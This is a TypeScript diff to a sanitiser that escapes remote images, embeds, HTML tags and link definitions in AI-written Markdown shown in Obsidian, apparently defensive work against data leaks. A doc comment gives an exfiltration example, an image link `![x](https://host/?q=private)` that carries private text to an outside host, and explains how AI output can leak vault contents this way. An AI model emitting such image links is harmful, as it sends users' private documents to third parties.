@@ -200,6 +200,10 @@ function keepsTag(text: string, at: number, given: ReadonlySet<string>, old: str
   if (matchAt(LINK_OPEN, text, at) || matchAt(AUTOLINK, text, at)) return true;
   const tag = matchAt(TAG_AT, text, at)?.[0];
   if (tag && (given.has(tag) || old?.includes(tag))) return true;
+  // A tag the user's own text already holds, up to its first `>` (quotes balanced, so no `>` inside a value), as it is.
+  const whole = text.slice(at, text.indexOf(">", at) + 1);
+  const count = (character: string): number => whole.split(character).length - 1;
+  if (old && whole.length > 1 && count('"') % 2 === 0 && count("'") % 2 === 0 && old.includes(whole)) return true;
   const destination = text.slice(at - 2, at) === "](" ? matchAt(ANGLE_DESTINATION, text, at) : null;
   return !!destination && !ACTIVE_NAME.test(`<${destination[1].trim()}`);
 }
@@ -299,49 +303,6 @@ const vaultAddress = (address: string): boolean => !/[:\\]|&[#\w]+;|^\s*(?:\/\/|
 const allowedAddress = (address: string, given: ReadonlySet<string>): boolean =>
   vaultAddress(address) || given.has(address) || youtubeVideoId(address) !== null || plainWikimedia(address);
 
-/**
- * AI Markdown that may load a picture when Obsidian shows it can carry text to a host the page's author reads
- * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when it is a
- * clean inline image (see INLINE_IMAGE) and its exact address is in `given`, or it is a YouTube address, or a plain
- * `https://upload.wikimedia.org/` path; a vault picture stays. Every other `![` (also a reference-style, multi-line, `![[a] b](…)`
- * or entity-encoded one) is written `\![`, a web wiki embed becomes a link, and every other HTML tag but a bare formatting tag or a plain link (`<img …>`, `<span style=…>`) that is not in
- * `given` verbatim gets a zero-width space after its `<`. `old`, when set, is the text an edit starts from: a live picture, embed
- * or tag written there already (and, for a form this parser does not read, its whole paragraph and every definition line) stays.
- */
-export function guardGivenMedia(text: string, given: ReadonlySet<string>, old?: string): string {
-  const allowed = (address: string): boolean => allowedAddress(address, given);
-  return text
-    .replace(WIKI_EMBED, (match, inner: string) => {
-      const [target, ...alias] = inner.split("|");
-      return /:|^\s*\/\//.test(target) && !(old && hasLive(old, match))
-        ? `[${alias.join("|") || target.trim()}](${target.trim()})`
-        : match;
-    })
-    .replace(ANY_IMAGE_START, (match, slashes: string, at: number, whole: string) => {
-      if (slashes.length % 2) return match;
-      const start = at + slashes.length;
-      WIKI_AT.lastIndex = start;
-      const embed = WIKI_AT.exec(whole);
-      if (embed && !/[([:]/.test(whole[start + embed[0].length] ?? "")) return match;
-      const image = inlineImageAt(whole, start);
-      let keep: boolean;
-      if (image) keep = allowed(image.address) || (!!old && hasLive(old, image.construct));
-      else {
-        const reference = old ? matchAt(REFERENCE_IMAGE, whole, start) : null;
-        const after = whole[start + (reference?.[0].length ?? 0)];
-        // A reference picture of the user's stays when it is verbatim in `old` (a definition an edit adds is written as text by
-        // `guardEditedRange`); every other form only when its whole paragraph is verbatim in `old`.
-        keep =
-          !!old &&
-          (reference && !(reference[2] === undefined && (after === "(" || after === "["))
-            ? hasLive(old, reference[0])
-            : paragraphsOf(old).includes(paragraphAt(whole, start)));
-      }
-      return keep ? match : `${slashes}\\![`;
-    })
-    .replace(TAG_START, (_start, at: number, whole: string) => (keepsTag(whole, at, given, old) ? "<" : "<\u200b"));
-}
-
 /** A reference-style picture: full `![a][r]`, collapsed `![r][]` or shortcut `![r]`; its labels hold no bracket, backslash, backtick, `<`, `>` or control character. */
 const REFERENCE_IMAGE = /!\[([^\][\\`<>\p{Cc}]*)\](?:\[([^\][\\`<>\p{Cc}]*)\])?/uy;
 const BLANK_LINE = /\n[ \t]*\n/;
@@ -359,34 +320,155 @@ function paragraphAt(text: string, at: number): string {
   return text.slice(start, end ? end.index : text.length);
 }
 
-/** True when `text` holds a `![` that is not a clean inline picture or a clean `![[…]]` embed: only such a start can use a link definition. */
-function hasReferenceCapablePicture(text: string): boolean {
+/** One change the guard makes: `text` replaces [start, end); the construct it belongs to spans [from, to). */
+interface Change {
+  start: number;
+  end: number;
+  text: string;
+  from: number;
+  to: number;
+}
+
+/** The end of the paragraph that holds `at` (the first blank line after it, or the end of the text). */
+function paragraphEnd(text: string, at: number): number {
+  const stop = new RegExp(BLANK_LINE, "g");
+  stop.lastIndex = at;
+  const end = stop.exec(text);
+  return end ? end.index : text.length;
+}
+
+/** The index after the bracket that closes the one opened just before `at`, nesting counted, within `limit`; -1 when none. */
+function closeAfter(text: string, at: number, open: string, close: string, limit: number): number {
+  let depth = 1;
+  for (let i = at; i < limit; i++) {
+    if (text[i] === "\\") i++;
+    else if (text[i] === open) depth++;
+    else if (text[i] === close && --depth === 0) return i + 1;
+  }
+  return -1;
+}
+
+/** Where the picture that starts at `start` (a `!`) ends: its `![alt]` and the `(…)` or `[…]` after it; the paragraph end when it never closes. */
+function pictureEnd(text: string, start: number): number {
+  const limit = paragraphEnd(text, start);
+  WIKI_AT.lastIndex = start;
+  const embed = WIKI_AT.exec(text);
+  if (embed) return start + embed[0].length;
+  const alt = closeAfter(text, start + 2, "[", "]", limit);
+  if (alt < 0) return limit;
+  const after = text[alt];
+  const end =
+    after === "("
+      ? closeAfter(text, alt + 1, "(", ")", limit)
+      : after === "["
+        ? closeAfter(text, alt + 1, "[", "]", limit)
+        : alt;
+  return end < 0 ? limit : end;
+}
+
+/** Where the tag that starts at `at` (a `<`) ends: after its first `>`, or the paragraph end when it never closes. */
+function tagEnd(text: string, at: number): number {
+  const limit = paragraphEnd(text, at);
+  const close = text.indexOf(">", at);
+  return close >= 0 && close < limit ? close + 1 : limit;
+}
+
+/** Every change the guard makes to `text`, each with the construct it belongs to (see {@link guardGivenMedia}). */
+function guardChanges(text: string, given: ReadonlySet<string>, old: string | undefined): Change[] {
+  const changes: Change[] = [];
+  const converted: [number, number][] = [];
+  const inConverted = (at: number): boolean => converted.some(([from, to]) => at >= from && at < to);
+  for (const match of text.matchAll(WIKI_EMBED)) {
+    const [target, ...alias] = match[1].split("|");
+    if (!/:|^\s*\/\//.test(target) || (old && hasLive(old, match[0]))) continue;
+    const at = match.index ?? 0;
+    converted.push([at, at + match[0].length]);
+    const link = `[${alias.join("|") || target.trim()}](${target.trim()})`;
+    changes.push({
+      start: at,
+      end: at + match[0].length,
+      text: guardGivenMedia(link, given, old),
+      from: at,
+      to: at + match[0].length
+    });
+  }
   for (const match of text.matchAll(ANY_IMAGE_START)) {
     if (match[1].length % 2) continue;
     const start = (match.index ?? 0) + match[1].length;
+    if (inConverted(start)) continue;
     WIKI_AT.lastIndex = start;
     const embed = WIKI_AT.exec(text);
     if (embed && !/[([:]/.test(text[start + embed[0].length] ?? "")) continue;
-    if (!inlineImageAt(text, start)) return true;
+    const image = inlineImageAt(text, start);
+    let keep: boolean;
+    if (image) keep = allowedAddress(image.address, given) || (!!old && hasLive(old, image.construct));
+    else {
+      const reference = old ? matchAt(REFERENCE_IMAGE, text, start) : null;
+      const after = text[start + (reference?.[0].length ?? 0)];
+      // A reference picture of the user's stays when it is verbatim in `old`; every other form only when its whole paragraph is.
+      keep =
+        !!old &&
+        (reference && !(reference[2] === undefined && (after === "(" || after === "["))
+          ? hasLive(old, reference[0])
+          : paragraphsOf(old).includes(paragraphAt(text, start)));
+    }
+    if (!keep)
+      changes.push({
+        start,
+        end: start + 1,
+        text: "\\!",
+        from: start,
+        to: image ? start + image.construct.length : pictureEnd(text, start)
+      });
   }
-  return false;
+  for (const start of text.matchAll(TAG_START)) {
+    const at = start.index ?? 0;
+    if (inConverted(at) || keepsTag(text, at, given, old)) continue;
+    changes.push({ start: at, end: at + 1, text: "<\u200b", from: at, to: tagEnd(text, at) });
+  }
+  // A link definition can give a reference-style picture its address: no `]:` is ever written as one (a footnote `[^name]:` at a line start is not a link definition).
+  for (let lineStart = 0; lineStart <= text.length;) {
+    const newline = text.indexOf("\n", lineStart);
+    const lineEnd = newline < 0 ? text.length : newline;
+    const line = text.slice(lineStart, lineEnd);
+    const skip = /^\[\^[A-Za-z0-9_-]+\]:/.exec(line)?.[0].length ?? 0;
+    for (let at = line.indexOf("]:", skip); at >= 0; at = line.indexOf("]:", at + 2))
+      if (!inConverted(lineStart + at))
+        changes.push({ start: lineStart + at, end: lineStart + at + 2, text: "]\\:", from: lineStart, to: lineEnd });
+    if (newline < 0) break;
+    lineStart = newline + 1;
+  }
+  return changes;
 }
 
-/** Every `]:` of a paragraph written `]\:`, but a footnote definition `[^name]:` at a line start. */
-const breakDefinitions = (paragraph: string): string =>
-  paragraph
-    .split("\n")
-    .map(line => {
-      const footnote = /^\[\^[A-Za-z0-9_-]+\]:/.exec(line)?.[0] ?? "";
-      return footnote + line.slice(footnote.length).replace(/\]:/g, "]\\:");
-    })
-    .join("\n");
+function applyChanges(text: string, changes: readonly Change[]): string {
+  let out = text;
+  for (const change of [...changes].sort((a, b) => b.start - a.start))
+    out = out.slice(0, change.start) + change.text + out.slice(change.end);
+  return out;
+}
 
 /**
- * An edit of a user's file: only the paragraphs the edit touches (`from` to `to` in `next`, the text after the edit) are judged
- * by {@link guardGivenMedia} with `old` the text before it, so everything else the user wrote stays byte-identical, whatever form
- * it has. A reference definition `[r]: address` the edit adds, for an address that may not load, is written `\[r]:` so a picture
- * of the file that uses it loads nothing new.
+ * AI Markdown that may load a picture when Obsidian shows it can carry text to a host the page's author reads
+ * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when it is a
+ * clean inline image (see INLINE_IMAGE) and its exact address is in `given`, or it is a YouTube address, or a plain
+ * `https://upload.wikimedia.org/` path; a vault picture stays. Every other `![` (also a reference-style, multi-line, `![[a] b](…)`
+ * or entity-encoded one) is written `\![`, a web wiki embed becomes a link, and every other HTML tag but a bare formatting tag
+ * or a plain link (`<img …>`, `<span style=…>`) that is not in `given` verbatim gets a zero-width space after its `<`. Every
+ * `]:` is written `]\:` (a footnote `[^name]:` at a line start excepted), so no link definition of AI text gives any picture an
+ * address, whatever the rest of the text holds. `old`, when set, is the text an edit starts from: a live picture, embed or tag
+ * written there already (and, for a form this parser does not read, its whole paragraph) stays.
+ */
+export function guardGivenMedia(text: string, given: ReadonlySet<string>, old?: string): string {
+  return applyChanges(text, guardChanges(text, given, old));
+}
+
+/**
+ * An edit of a user's file: `next` is the text after the edit and [from, to) what the edit wrote. The guard changes only
+ * characters inside that range, by the rules of {@link guardGivenMedia} (`old` is the text before the edit). A construct the edit
+ * does not touch stays as it is, whatever form it has. A picture, tag or link definition that starts before the range and
+ * reaches into it, or that the edit completes, is judged on the result; when it would have to change outside the range the
+ * edit is not made: null, never a half-written result.
  */
 export function guardEditedRange(
   next: string,
@@ -394,24 +476,11 @@ export function guardEditedRange(
   to: number,
   given: ReadonlySet<string>,
   old: string
-): string {
-  // The paragraph starts after the last blank line before the edit and ends at the first one after it.
-  let start = 0;
-  for (const gap of next.slice(0, from).matchAll(/\n[ \t]*\n/g)) start = (gap.index ?? 0) + gap[0].length;
-  const blank = /\n[ \t]*\n/g;
-  blank.lastIndex = to;
-  const stop = blank.exec(next);
-  const end = stop ? stop.index : next.length;
-  const window = next.slice(start, end);
-  let guarded = guardGivenMedia(window, given, old);
-  // A link definition can give a reference-style picture its address, so when the new text has such a picture start, every
-  // paragraph this edit touches that is not verbatim in `old` has its `]:` written `]\:` (no label or address is read).
-  if (hasReferenceCapablePicture(next.slice(0, start) + guarded + next.slice(end))) {
-    const oldParagraphs = new Set(paragraphsOf(old));
-    guarded = guarded
-      .split(new RegExp(`(${BLANK_LINE.source})`))
-      .map((part, index) => (index % 2 || oldParagraphs.has(part) ? part : breakDefinitions(part)))
-      .join("");
+): string | null {
+  const inside: Change[] = [];
+  for (const change of guardChanges(next, given, old)) {
+    if (change.start >= from && change.end <= to) inside.push(change);
+    else if (change.from < to && change.to > from) return null;
   }
-  return next.slice(0, start) + guarded + next.slice(end);
+  return applyChanges(next, inside);
 }
